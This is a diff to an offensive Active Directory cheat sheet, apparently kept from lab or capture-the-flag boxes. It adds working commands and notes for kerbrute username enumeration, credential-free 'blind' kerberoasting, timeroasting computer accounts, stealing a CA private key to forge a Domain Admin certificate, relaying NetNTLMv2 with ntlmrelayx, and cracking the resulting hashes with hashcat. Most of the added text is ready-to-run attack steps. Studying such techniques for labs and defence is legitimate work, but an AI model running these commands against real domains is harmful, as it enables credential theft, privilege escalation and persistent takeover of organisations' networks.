@@ -193,6 +193,17 @@ Closing SMB/LDAP without fixing ACLs is false security — ADWS (9389) carries
 the same write primitives.
 
 * 8. AD — Kerberos attacks
+#+begin_note
+*Black-box first move — turn "no users" into "some users".* No creds, no
+foothold → build a username list (OSINT the target org; first.last / f.last /
+flast permutations; generic SecLists as fallback) and validate with kerbrute,
+which reads the KDC's differing error codes, so it finds valid principals with
+no login and no lockout.
+#+end_note
+#+begin_src sh
+kerbrute userenum -d domain.local --dc DC01 users.txt     # → valid_users.txt
+#+end_src
+
 #+begin_src sh
 # Kerberoast (SPN accounts) — fix clock skew first (§1)
 GetUserSPNs.py domain.local/USER:'PASS' -dc-ip $ip -request -outputfile kerb.txt
@@ -202,8 +213,38 @@ hashcat -m 13100 kerb.txt /usr/share/wordlists/rockyou.txt
 GetNPUsers.py domain.local/ -usersfile users.txt -no-pass -dc-ip $ip
 hashcat -m 18200 asrep.txt /usr/share/wordlists/rockyou.txt
 
+# Blind / no-preauth kerberoast — roast SPN accounts with NO creds, using a
+# DONT_REQ_PREAUTH account as the vehicle (its own AS-REP need not crack)
+GetUserSPNs.py -no-preauth NOPREAUTH_USER -usersfile valid_users.txt -dc-host $ip domain.local/
+hashcat -m 13100 blind.krb5tgs rockyou.txt -r /usr/share/hashcat/rules/best64.rule
+
 # Targeted kerberoast (needs GenericWrite/GenericAll to set an SPN)
 python3 targetedKerberoast.py -v -d domain.local -u USER -p 'PASS'
+#+end_src
+
+#+begin_note
+*Blind kerberoast = kerberoast without a password.* Normal kerberoasting needs
+a TGT (so, creds). If any account has =DONT_REQ_PREAUTH=, the KDC answers its
+AS-REQ with no password — and through it you can request a ticket for
+*another* account's SPN, getting a TGS-REP sealed with that *target's* key to
+crack offline. So an uncrackable AS-REP account is still a weapon: use it as
+the vehicle to roast whoever owns an SPN (see Triathlon).
+#+end_note
+
+#+begin_note
+*Timeroast — unauth, cracks weak COMPUTER account passwords.* Not Kerberos:
+Windows authenticated time sync (MS-SNTP, UDP/123) returns an NTP reply with a
+MAC keyed on the queried *computer* account's NT hash, and the DC does NOT
+authenticate the requester. With zero creds you ask the DC for the "time hash"
+of any RID and crack it offline. Machine passwords are normally 120 random
+chars (uncrackable) — the wins are accounts whose password was set manually or
+never rotates (appliances, mis-provisioned hosts), plus free unauthenticated
+computer/RID enumeration.
+#+end_note
+#+begin_src sh
+# only needs UDP/123 to the DC — no domain creds (Secura's timeroast.py)
+python3 timeroast.py $dc -o timeroast.hashes
+hashcat -m 31300 timeroast.hashes /usr/share/wordlists/rockyou.txt
 #+end_src
 
 * 9. AD — ACL abuse (each edge → one action)
@@ -280,6 +321,25 @@ certipy-ad auth -pfx administrator.pfx -dc-ip $ip -ldap-shell -ldap-scheme ldap
 add_user_to_group USER "Domain Admins"
 #+end_src
 
+** Stolen CA key → forge any cert (Golden Certificate / DPERSIST1)
+#+begin_note
+No vulnerable template required. *Local admin on the CA host* → steal the CA's
+own DPAPI-protected private key, then forge+sign a client-auth cert for *any*
+principal (e.g. a DA). The DC trusts it because the CA signed it, and it
+survives the victim's password changes (tied to the CA key, not the password).
+#+end_note
+#+begin_src sh
+# 1) steal the CA private key — target the CA HOST (often NOT the DC)
+certipy ca -backup -ca 'DOMAIN-CA' -username USER@domain.local -password 'PASS' \
+  -dc-ip $ip -target CA-HOST                        # → DOMAIN-CA.pfx
+# 2) forge a DA cert. -sid (KB5014754 strong mapping) AND -crl ldap:/// (satisfy
+#    the PKINIT revocation/trust check) are BOTH needed, or auth = "not trusted"
+certipy forge -ca-pfx DOMAIN-CA.pfx -upn dauser@domain.local \
+  -sid S-1-5-21-...-RID -crl ldap:///               # → dauser_forged.pfx
+# 3) PKINIT → TGT + NT hash (UnPAC-the-hash)
+certipy auth -pfx dauser_forged.pfx -dc-ip $ip -username dauser -domain domain.local
+#+end_src
+
 * 11. Credential access & dumping
 #+begin_src sh
 # DCSync (needs replication rights / WriteDacl on domain → dacledit first)
@@ -322,6 +382,15 @@ hashcat -a0 -m5600 ntlmv2.hash /usr/share/wordlists/rockyou.txt
 NTLMv2 is challenge/response — it must be *cracked*, it is NOT pass-the-hash.
 A =.lnk= whose icon is =\\$lhost\share\x.ico= coerces auth on mere folder view.
 
+#+begin_note
+*Can't crack a NetNTLMv2? Relay it.* Relay needs SMB signing OFF on the target
+(recon flags it) and can't go back to the origin host. If the relayed identity
+is a local admin on the target, you get its SAM/LSA.
+#+end_note
+#+begin_src sh
+ntlmrelayx.py -t smb://TARGET -smb2support      # stop responder first (frees 445)
+#+end_src
+
 * 13. Lateral movement & credential reuse
 #+begin_src sh
 # WinRM (needs Remote Management Users or admin)
@@ -337,7 +406,7 @@ nxc winrm $ip -u USER -H '<hash>'
 by DIFFERENT groups (Remote Management Users vs Remote Desktop Users) — a WinRM
 failure says nothing about RDP. Always try both. When a spray tool flags every
 pair valid, its failure string moved under rate-limiting — verify by hand.
-#+end_src
+#+end_note
 
 RunasCs (spawn a shell as another *local* user you have creds for):
 #+begin_src powershell
@@ -509,15 +578,27 @@ hashcat -m 18200 asrep.txt rockyou.txt      # AS-REP
 hashcat -m 1000  nt.txt    rockyou.txt      # NTLM
 hashcat -m 5600  ntlmv2.txt rockyou.txt     # NetNTLMv2 (Responder)
 hashcat -m 3200  bcrypt.txt rockyou.txt     # bcrypt
+hashcat -m 31300 timeroast.txt rockyou.txt  # MS-SNTP (timeroast — computer accts)
 
 keepass2john Database.kdb > h ; john h --wordlist=rockyou.txt
 pdf2john "doc.pdf"         > h ; john h --wordlist=rockyou.txt
 #+end_src
 
+#+begin_note
+*Rules beat a bigger wordlist.* When rockyou alone fails on a TGS/AS-REP/NTLM
+blob, add =-r /usr/share/hashcat/rules/best64.rule= before reaching for a larger
+list — most lab passwords are a dictionary word + trivial mangle, which lives in
+=wordlist × best64=.
+#+end_note
+
 * 20. Pitfalls I keep hitting (read before you rage)
 - *Clock skew* (=KRB_AP_ERR_SKEW=) → =ntpdate $dc= before any Kerberos.
 - *No LDAPS (636)* → add =-ldap-scheme ldap= to certipy.
 - *PKINIT unsupported/expired* → certipy =-ldap-shell= (Schannel).
+- *Forged cert → "client not trusted"* → PKINIT revocation check, not the SID:
+  add =-crl ldap:///= to the =forge= (=-sid= handles KB5014754 strong mapping).
+- *certipy =ca -backup= fails* → CA role on a member server, not the DC? point
+  =-target= at the CA host.
 - *certipy "vulnerable" is user-relative* → enumerate as the principal holding
   the right; a base user often can't enroll on the ESC1 template.
 - *BloodHound is partial & dated* → misses local groups + deleted objects;
@@ -546,6 +627,7 @@ Every tool used across these boxes, grouped by the moment you need it.
 | =feroxbuster=/=gobuster= | directory brute on a web server (gobuster's native proxy for tunnels)       |
 | =ffuf=                   | vhost/subdomain fuzzing, and any POST fuzz (login spray, username oracle)   |
 | =wpscan=                 | WordPress plugin + user enumeration                                         |
+| =kerbrute=               | black-box user enum: validate names via KDC errors, no login/lockout        |
 
 ** AD graph & ACL/CS abuse
 | Tool                        | Reach for it when...                                                     |
@@ -556,6 +638,7 @@ Every tool used across these boxes, grouped by the moment you need it.
 |                             | clear logonHours, restore a deleted account, =get writable= raw DACLs    |
 | =net rpc password=          | reset a password over SMB (GenericAll / ForceChangePassword), no tooling |
 | =certipy-ad=                | find & abuse AD CS (ESC1/3/7); auth the pfx (PKINIT or =-ldap-shell=)     |
+| =certipy ca/forge=          | CA host owned → steal CA key (=ca -backup=) and =forge= a DA cert (Golden)|
 | =dacledit.py=               | write an ACE — e.g. grant yourself DCSync with WriteDacl on the domain   |
 
 ** Kerberos, cracking & credential access
@@ -563,6 +646,8 @@ Every tool used across these boxes, grouped by the moment you need it.
 |------------------------+-------------------------------------------------------------------------------|
 | =GetUserSPNs.py=       | kerberoast SPN accounts (fix clock skew first)                                |
 | =GetNPUsers.py=        | AS-REP roast users without preauth                                            |
+| =GetUserSPNs -no-preauth= | blind kerberoast — roast SPNs with NO creds via a DONT_REQ_PREAUTH acct    |
+| =timeroast.py=         | unauth MS-SNTP roast: pull computer-acct "time hashes" off the DC, crack weak |
 | =targetedKerberoast.py=| kerberoast after writing an SPN (you hold GenericWrite)                       |
 | =getST.py=             | S4U / request service tickets (RBCD, impersonation)                           |
 | =secretsdump.py=       | dump SAM/LSA/NTDS — DCSync, local hives, or an offline =ntds.dit=             |
@@ -573,6 +658,7 @@ Every tool used across these boxes, grouped by the moment you need it.
 | =keepass2john=/=pdf2john= | turn a .kdbx / .pdf into a crackable hash                                  |
 | =responder=            | capture NetNTLMv2 from coerced auth (=-I tun0=)                               |
 | =ntlm_theft=           | generate the coercion files (.lnk/.scf/...) to drop or upload                 |
+| =ntlmrelayx.py=        | relay coerced NTLMv2 to a signing-off host; dump its SAM/LSA if local admin   |
 
 ** Access, lateral movement & pivoting
 | Tool               | Reach for it when...                                                              |
